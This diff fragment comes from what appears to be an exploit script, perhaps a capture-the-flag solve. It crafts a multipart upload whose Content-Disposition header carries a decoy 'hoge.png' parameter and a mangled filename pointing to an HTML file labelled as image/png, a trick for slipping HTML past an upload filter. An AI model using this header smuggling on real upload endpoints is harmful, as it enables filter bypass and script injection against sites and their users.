@@ -58,7 +58,7 @@ fetch('/upload', {{method:'POST', body:form}}).then(() => {{
 boundary = "----BlackoutHtml" + uuid.uuid4().hex
 multipart = (
     f"--{boundary}\r\n"
-    f'Content-Disposition: form-data; name="file"; a="hoge.png"; "filename"=/{html_name}\r\n'
+    f'Content-Disposition: form-data; name="file"; a="hoge.png"; "filename="/{html_name}\r\n'
     "Content-Type: image/png\r\n\r\n"
 ).encode() + html + f"\r\n--{boundary}--\r\n".encode()
 
